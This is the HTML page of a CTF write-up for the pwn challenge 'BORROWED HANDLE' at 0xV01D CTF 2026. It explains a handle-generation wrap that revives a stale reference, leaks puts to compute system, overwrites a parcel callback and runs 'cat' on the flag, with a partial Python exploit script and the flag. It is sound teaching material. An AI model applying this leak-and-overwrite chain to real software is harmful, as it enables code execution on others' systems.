@@ -1,0 +1,157 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>BORROWED HANDLE · 0xV01D CTF 2026 write-ups</title>
+<meta name="description" content="An 8-slot object table hands out handles with a 16-bit generation. Release advances the generation by the object&#x27;s own length instead of a constant, and references are never removed. Payloads of 1023 bytes add 1024 per release, so 64 releases on slot 1 wrap the generation back to the stale handle&#x27;s value. The recycled slot then leaks `puts` through the stale reference, `EDIT` overwrites the parcel callback, and `FLUSH` runs `system(&quot;cat &lt;flag&gt;&quot;)`. PWN, 49 pts at 0xV01D CTF 2026.">
+<link rel="canonical" href="https://0xv01d-ctf-2026-writeups.pages.dev/writeups/borrowed-handle/">
+<meta name="theme-color" content="#0e1318">
+<meta name="color-scheme" content="dark light">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="0xV01D CTF 2026 write-ups">
+<meta property="og:title" content="BORROWED HANDLE · 0xV01D CTF 2026 write-ups">
+<meta property="og:description" content="An 8-slot object table hands out handles with a 16-bit generation. Release advances the generation by the object&#x27;s own length instead of a constant, and references are never removed. Payloads of 1023 bytes add 1024 per release, so 64 releases on slot 1 wrap the generation back to the stale handle&#x27;s value. The recycled slot then leaks `puts` through the stale reference, `EDIT` overwrites the parcel callback, and `FLUSH` runs `system(&quot;cat &lt;flag&gt;&quot;)`. PWN, 49 pts at 0xV01D CTF 2026.">
+<meta property="og:url" content="https://0xv01d-ctf-2026-writeups.pages.dev/writeups/borrowed-handle/">
+<meta property="og:image" content="https://0xv01d-ctf-2026-writeups.pages.dev/assets/og/borrowed-handle.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="BORROWED HANDLE · 0xV01D CTF 2026 write-ups">
+<meta name="twitter:description" content="An 8-slot object table hands out handles with a 16-bit generation. Release advances the generation by the object&#x27;s own length instead of a constant, and references are never removed. Payloads of 1023 bytes add 1024 per release, so 64 releases on slot 1 wrap the generation back to the stale handle&#x27;s value. The recycled slot then leaks `puts` through the stale reference, `EDIT` overwrites the parcel callback, and `FLUSH` runs `system(&quot;cat &lt;flag&gt;&quot;)`. PWN, 49 pts at 0xV01D CTF 2026.">
+<meta name="twitter:image" content="https://0xv01d-ctf-2026-writeups.pages.dev/assets/og/borrowed-handle.jpg">
+<link rel="icon" href="/assets/mark.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="/assets/apple-touch-icon.png">
+<script>(function(){try{var t=localStorage.getItem("v01d-theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<link rel="stylesheet" href="/assets/site.css?v=1">
+<link rel="stylesheet" href="/assets/code.css?v=1">
+<script src="/assets/site.js?v=1" defer></script>
+</head>
+<body class="page-writeup">
+<a class="skip" href="#main">Skip to content</a>
+<header class="topbar">
+  <div class="wrap">
+    <div class="topbar-inner">
+      <a class="brand" href="/" aria-label="0xV01D CTF 2026 write-ups, home">
+        <img class="mark" src="/assets/mark.png" alt="" width="32" height="32">
+        <span class="brand-text"><b>0xV01D</b><small>THE FINAL EXPLOIT 2026</small></span>
+      </a>
+      <nav class="pillnav" id="pillnav" aria-label="Main"><a href="/#board">Board</a><a href="/#log">Solve log</a><a href="/#rank">Rank</a><a href="/#about">About</a></nav>
+      <div class="topbar-actions">
+        <button class="ghost-btn theme-btn" type="button" data-theme-toggle aria-label="Switch to light theme" title="Switch theme"><span class="theme-ico ico-sun"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></span><span class="theme-ico ico-moon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 14.5A8.5 8.5 0 0 1 9.5 4a8.5 8.5 0 1 0 10.5 10.5Z"/></svg></span></button>
+        <a class="ghost-btn" href="https://github.com/zhameersheraz/0xV01D-CTF-2026-Writeups" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 .5C5.65.5.5 5.65.5 12a11.5 11.5 0 0 0 7.86 10.92c.58.1.79-.25.79-.56v-2c-3.2.7-3.88-1.37-3.88-1.37-.53-1.34-1.29-1.7-1.29-1.7-1.05-.72.08-.7.08-.7 1.16.08 1.77 1.2 1.77 1.2 1.03 1.77 2.7 1.26 3.36.96.1-.75.4-1.26.73-1.55-2.55-.29-5.24-1.28-5.24-5.7 0-1.26.45-2.29 1.19-3.1-.12-.29-.52-1.46.11-3.05 0 0 .97-.31 3.18 1.18a11 11 0 0 1 5.79 0c2.2-1.49 3.17-1.18 3.17-1.18.63 1.59.23 2.76.12 3.05.74.81 1.18 1.84 1.18 3.1 0 4.43-2.69 5.4-5.25 5.69.41.36.78 1.06.78 2.14v3.17c0 .31.2.67.8.56A11.5 11.5 0 0 0 23.5 12C23.5 5.65 18.35.5 12 .5Z"/></svg><span>GitHub</span></a>
+        <button class="menu-btn" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="pillnav"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </div>
+</header>
+<section class="banner wu-banner">
+  <div class="wrap banner-inner">
+    <a class="crumb" href="/#board"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 18l-6-6 6-6"/></svg> All write-ups</a>
+    <p class="banner-eyebrow">PWN · 49 pts · Anas · Dec 31, 2026 · 2:41 PM</p>
+    <h1>BORROWED HANDLE</h1>
+    <p class="banner-sub">An 8-slot object table hands out handles with a 16-bit generation. Release advances the generation by the object&#x27;s own length instead of a constant, and references are never removed. Payloads of 1023 bytes add 1024 per release, so 64 releases on slot 1 wrap the generation back to the stale handle&#x27;s value. The recycled slot then leaks `puts` through the stale reference, `EDIT` overwrites the parcel callback, and `FLUSH` runs `system(&quot;cat &lt;flag&gt;&quot;)`.</p>
+  </div>
+</section><div class="wrap">
+  <div class="wu-layout">
+    <aside class="toc" aria-label="On this page"><p class="toc-title">On this page</p><ol><li class="toc-h2"><a href="#challenge">Challenge</a></li><li class="toc-h2"><a href="#solution">Solution</a></li><li class="toc-h3"><a href="#the-service">The service</a></li><li class="toc-h3"><a href="#the-wrap">The wrap</a></li><li class="toc-h3"><a href="#the-chain">The chain</a></li><li class="toc-h3"><a href="#the-script">The script</a></li><li class="toc-h2"><a href="#flag">Flag</a></li></ol></aside>
+    <div>
+      <details class="toc-mobile"><summary>On this page<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"/></svg></summary><ol><li class="toc-h2"><a href="#challenge">Challenge</a></li><li class="toc-h2"><a href="#solution">Solution</a></li><li class="toc-h3"><a href="#the-service">The service</a></li><li class="toc-h3"><a href="#the-wrap">The wrap</a></li><li class="toc-h3"><a href="#the-chain">The chain</a></li><li class="toc-h3"><a href="#the-script">The script</a></li><li class="toc-h2"><a href="#flag">Flag</a></li></ol></details>
+      <article class="prose">
+<h2 id="challenge">Challenge</h2>
+<blockquote>
+<p>A native service opens on your instance. It keeps strings and parcels in an 8-slot object table and hands out references; every acquire reply also shows the raw handle, generation included. Objects can be closed, but their references stay in the table forever.</p>
+<p>Two quiet design decisions do all the damage: how the generation in the handle advances when an object is released, and what happens to a JNI-style string copy after it is released.</p>
+<p>A reference is not the object. It is a rumor about the object.</p>
+<p>Category: pwn. Difficulty: very hard.</p>
+<p>Flag format: 0xV01D{...}</p>
+</blockquote>
+<figure class="shot"><img alt="The BORROWED HANDLE challenge dialog and instance" decoding="async" height="887" loading="lazy" src="/assets/borrowed-handle/01-challenge.webp" width="487"/></figure>
+<p>Handout: <code>BORROWED HANDLE.zip</code> with the full source (<code>service.c</code>, <code>art_sim.c</code>, <code>harness_stdio.c</code>) and the exact <code>libc.so.6</code> (glibc, x86-64; <code>puts</code> at <code>0x87a00</code>, <code>system</code> at <code>0x58780</code>). Instance: <code>nc borrowed.txtt.xyz 12190</code>, dynamic tag <code>_b988c8b2</code>.</p>
+<h2 id="solution">Solution</h2>
+<h3 id="the-service">The service</h3>
+<p><code>service.c</code> keeps <code>NSLOTS = 8</code> slots and <code>NREFS = 1024</code> references. A handle is <code>((slot + 1) &lt;&lt; 16) | gen</code>, where <code>gen</code> is a 16-bit generation stored in the slot. Strings take the even slots (0, 2, 4, 6), parcels the odd slots (1, 3, 5, 7), and each type has its own 4-entry FIFO queue; a released slot goes to the back of its type's queue.</p>
+<ul>
+<li><code>release(handle)</code>: <code>gen = (gen + obj.len + 1) &amp; 0xffff</code>, the object is freed, the slot is pushed to its FIFO.</li>
+<li><code>resolve(handle)</code>: the slot index is <code>(handle &gt;&gt; 16) - 1</code>; it returns the pointer only when <code>slots[slot].gen == (handle &amp; 0xffff)</code> and <code>ptr != NULL</code>.</li>
+<li>References are appended and never reused; a reference keeps its handle after the object is closed, so it becomes a stale alias with the original <code>serial</code>.</li>
+<li><code>READ</code> on a stale reference (serial differs from the slot's current serial) dumps the first 16 bytes of whatever object now occupies the slot.</li>
+<li><code>EDIT &lt;ref&gt; &lt;n&gt; &lt;hex&gt;</code> writes 8 to 16 bytes at offset 0 of <code>resolve(ref.handle)</code>, with no serial and no type check.</li>
+<li><code>FLUSH &lt;ref&gt;</code> requires a parcel reference, checks <code>magic == "BORROWED"</code>, then calls <code>parcel-&gt;cb(cmd)</code>. <code>cb</code> is <code>puts</code> by default and <code>cmd</code> is <code>"cat &lt;flag path&gt;"</code>.</li>
+</ul>
+<p>A parcel starts with <code>cb</code> (8 bytes), <code>magic</code> (8 bytes), <code>len</code> (4), padding, then the inline payload. So the stale <code>READ</code> gives <code>puts</code> and the magic, and <code>EDIT</code> can turn <code>cb</code> into <code>system</code>.</p>
+<figure class="shot"><img alt="the service: handle layout, slots, refs, release, resolve and the three commands" decoding="async" height="820" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/borrowed-handle/02-service.webp" srcset="/assets/borrowed-handle/02-service-720.webp 720w, /assets/borrowed-handle/02-service.webp 1240w" width="1240"/></figure>
+<h3 id="the-wrap">The wrap</h3>
+<p>The first parcel goes to slot 1 with gen 0, serial 1, handle <code>0x20000</code>; its reference is ref 0. With a 1023-byte payload every release adds <code>len + 1 = 1024</code> to the slot's generation. One <code>REL 0</code> moves gen 0 to 1024 and the parcel queue from <code>[1,3,5,7]</code> to <code>[3,5,7,1]</code>.</p>
+<p>Each round allocates 4 parcels of 1023 bytes (slots 3, 5, 7, 1) and releases all four in order. Every slot gets +1024 and the FIFO comes back as <code>[3,5,7,1]</code>, so slot 1 is again the 4th parcel of the next round. After 63 rounds slot 1's generation is <code>1024 + 63 * 1024 = 65536</code>, which is 0 modulo 2^16, and the queue is <code>[3,5,7,1]</code>.</p>
+<p>Four empty parcels now land in slots 3, 5, 7 and 1. The fourth is a new parcel in slot 1 with gen 0, serial 257 and handle <code>0x20000</code>, so stale ref 0 (gen 0, serial 1) resolves again and its serial differs. Budget: 257 references of 1024 and 513 command lines in one connection.</p>
+<figure class="shot"><img alt="the wrap: REL 0, 63 rounds of four big parcels, four empty parcels, slot 1 at gen 0 again" decoding="async" height="820" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/borrowed-handle/03-wrap.webp" srcset="/assets/borrowed-handle/03-wrap-720.webp 720w, /assets/borrowed-handle/03-wrap.webp 1240w" width="1240"/></figure>
+<h3 id="the-chain">The chain</h3>
+<p><code>READ 0</code> answers <code>DATA: 007a7f7da47e0000424f52524f574544</code>: the new parcel's <code>cb</code> is <code>puts</code> at <code>0x7ea47d7f7a00</code>, and the next 8 bytes are <code>BORROWED</code>. With the provided libc, <code>puts</code> offset <code>0x87a00</code> gives base <code>0x7ea47d770000</code>, and <code>system = base + 0x58780 = 0x7ea47d7c8780</code>.</p>
+<p><code>EDIT 0 8 &lt;system as 8 little-endian bytes&gt;</code> overwrites the callback. <code>FLUSH 0</code> still sees the magic, calls <code>system("cat /flag/flag.txt")</code>, and the flag is printed before the <code>OK</code> reply.</p>
+<figure class="shot"><img alt="the chain: READ leaks puts, EDIT writes system, FLUSH runs the harness command" decoding="async" height="800" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/borrowed-handle/04-chain.webp" srcset="/assets/borrowed-handle/04-chain-720.webp 720w, /assets/borrowed-handle/04-chain.webp 1240w" width="1240"/></figure>
+<p>The service printed <code>0xV01D{outer_paint_stores_oak_vine_tilts_terrace}OK</code> with no newline between the flag and <code>OK</code>. The instance's dynamic tag is <code>_b988c8b2</code>, so the flag to submit is <code>0xV01D{outer_paint_stores_oak_vine_tilts_terrace_b988c8b2}</code>.</p>
+<figure class="shot"><img alt="rendered transcript: exploit.py wraps slot 1, leaks puts, edits cb, flushes for the flag" decoding="async" height="474" loading="lazy" src="/assets/borrowed-handle/05-run.webp" width="635"/></figure>
+<h3 id="the-script">The script</h3>
+<div class="code-block"><div class="code-head"><span class="code-lang">python</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-python"><span class="nb">print</span><span class="p">(</span><span class="s2">"first parcel:"</span><span class="p">,</span> <span class="n">parcel</span><span class="p">(</span><span class="mi">1023</span><span class="p">))</span>
+<span class="k">if</span> <span class="n">cmd</span><span class="p">(</span><span class="s2">"REL 0"</span><span class="p">)</span> <span class="o">!=</span> <span class="s2">"OK"</span><span class="p">:</span>
+    <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">"rel 0 failed"</span><span class="p">)</span>
+<span class="k">for</span> <span class="n">rnd</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">63</span><span class="p">):</span>
+    <span class="n">refs</span> <span class="o">=</span> <span class="p">[</span><span class="nb">int</span><span class="p">(</span><span class="n">parcel</span><span class="p">(</span><span class="mi">1023</span><span class="p">)</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">"r="</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span><span class="o">.</span><span class="n">split</span><span class="p">()[</span><span class="mi">0</span><span class="p">])</span> <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">4</span><span class="p">)]</span>
+    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="n">refs</span><span class="p">:</span>
+        <span class="k">if</span> <span class="n">cmd</span><span class="p">(</span><span class="s2">"REL </span><span class="si">%d</span><span class="s2">"</span> <span class="o">%</span> <span class="n">i</span><span class="p">)</span> <span class="o">!=</span> <span class="s2">"OK"</span><span class="p">:</span>
+            <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">"rel failed"</span><span class="p">)</span>
+<span class="n">last</span> <span class="o">=</span> <span class="kc">None</span>
+<span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">4</span><span class="p">):</span>
+    <span class="n">last</span> <span class="o">=</span> <span class="n">parcel</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">h</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">last</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">"h="</span><span class="p">)[</span><span class="mi">1</span><span class="p">],</span> <span class="mi">16</span><span class="p">)</span>
+<span class="k">if</span> <span class="n">h</span> <span class="o">!=</span> <span class="mh">0x20000</span><span class="p">:</span>
+    <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">"unexpected handle </span><span class="si">%#x</span><span class="s2">"</span> <span class="o">%</span> <span class="n">h</span><span class="p">)</span>
+<span class="n">r</span> <span class="o">=</span> <span class="n">cmd</span><span class="p">(</span><span class="s2">"READ 0"</span><span class="p">)</span>
+<span class="n">leak</span> <span class="o">=</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="n">r</span><span class="p">[</span><span class="mi">6</span><span class="p">:])</span>
+<span class="n">puts</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s2">"&lt;Q"</span><span class="p">,</span> <span class="n">leak</span><span class="p">[:</span><span class="mi">8</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="k">if</span> <span class="n">leak</span><span class="p">[</span><span class="mi">8</span><span class="p">:</span><span class="mi">16</span><span class="p">]</span> <span class="o">!=</span> <span class="sa">b</span><span class="s2">"BORROWED"</span><span class="p">:</span>
+    <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">"slot 1 is not a parcel"</span><span class="p">)</span>
+<span class="n">system</span> <span class="o">=</span> <span class="n">puts</span> <span class="o">-</span> <span class="n">PUTS_OFF</span> <span class="o">+</span> <span class="n">SYSTEM_OFF</span>
+<span class="n">cmd</span><span class="p">(</span><span class="s2">"EDIT 0 8 "</span> <span class="o">+</span> <span class="n">struct</span><span class="o">.</span><span class="n">pack</span><span class="p">(</span><span class="s2">"&lt;Q"</span><span class="p">,</span> <span class="n">system</span><span class="p">)</span><span class="o">.</span><span class="n">hex</span><span class="p">())</span>
+<span class="n">f</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="sa">b</span><span class="s2">"FLUSH 0</span><span class="se">\n</span><span class="s2">"</span><span class="p">)</span>
+</code></pre></div>
+<figure class="shot"><img alt="exploit.py: the wrap and the chain, annotated" decoding="async" height="1034" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/borrowed-handle/06-script.webp" srcset="/assets/borrowed-handle/06-script-720.webp 720w, /assets/borrowed-handle/06-script.webp 1232w" width="1232"/></figure>
+<h2 id="flag">Flag</h2>
+<div class="flag-end"><details class="flag-spoiler">
+<summary>
+<span class="fs-icon"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><circle cx="8" cy="15" r="4"></circle><path d="m11 12 8-8M15 8l3 3M18 5l2 2"></path></svg></span>
+<span class="fs-text"><span class="fs-closed">Reveal flag</span><span class="fs-open">Flag revealed</span></span>
+<span class="fs-hint">spoiler</span>
+</summary>
+<div class="flag-body">
+<code data-copy="0xV01D{outer_paint_stores_oak_vine_tilts_terrace_b988c8b2}" title="Click to copy">0xV01D{outer_paint_stores_oak_vine_tilts_terrace_b988c8b2}</code>
+<button class="copy-btn" data-copy="0xV01D{outer_paint_stores_oak_vine_tilts_terrace_b988c8b2}" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button>
+</div>
+</details></div>
+      </article>
+      <div class="wu-files"><span class="wu-files-label">Solver and sources</span><button class="file-link forum-title" type="button" data-copy="[PWN] BORROWED HANDLE - 0xZen" title="Copy the forum post title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg> [PWN] BORROWED HANDLE - 0xZen</button><a class="file-link" href="https://github.com/zhameersheraz/0xV01D-CTF-2026-Writeups/blob/main/writeups/borrowed-handle/writeup.md" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> markdown source</a></div>
+      <nav class="wu-next" aria-label="More write-ups"><a class="next-card" href="/writeups/guardian-angel/"><span class="next-dir">Older solve</span><span class="next-title">Guardian Angel</span><span class="next-meta">MOBILE · 49 pts</span></a><a class="next-card is-next" href="/writeups/vaultline-authenticator/"><span class="next-dir">Newer solve</span><span class="next-title">Vaultline Authenticator</span><span class="next-meta">MOBILE · 49 pts</span></a></nav>
+    </div>
+  </div>
+</div>
+<footer class="site-foot">
+  <div class="wrap foot-inner">
+    <span class="foot-brand"><img class="mark" src="/assets/mark.png" alt="" width="32" height="32"> zham · 0xZen · solo entry</span>
+    <nav class="foot-links" aria-label="Elsewhere">
+      <a href="https://github.com/zhameersheraz/0xV01D-CTF-2026-Writeups" target="_blank" rel="noopener">GitHub repo</a>
+      <a href="https://0xv01d-ctf-2026-writeups.pages.dev/">0xv01d-ctf-2026-writeups.pages.dev</a>
+      <a href="https://zhameer.tampugao.workers.dev/writeups">Portfolio</a>
+    </nav>
+    <p class="foot-note">0xV01D CTF 2026 write-ups by zham. Static site, built from markdown. Challenge names and points belong to 0xV01D and its authors.</p>
+  </div>
+</footer>
+
+<dialog id="lightbox" class="lightbox" aria-label="Image viewer">
+  <div class="lightbox-inner">
+    <button class="lb-close" type="button" aria-label="Close image viewer">×</button>
+    <img src="data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw==" alt="">
+  </div>
+</dialog>
+</body>
+</html>
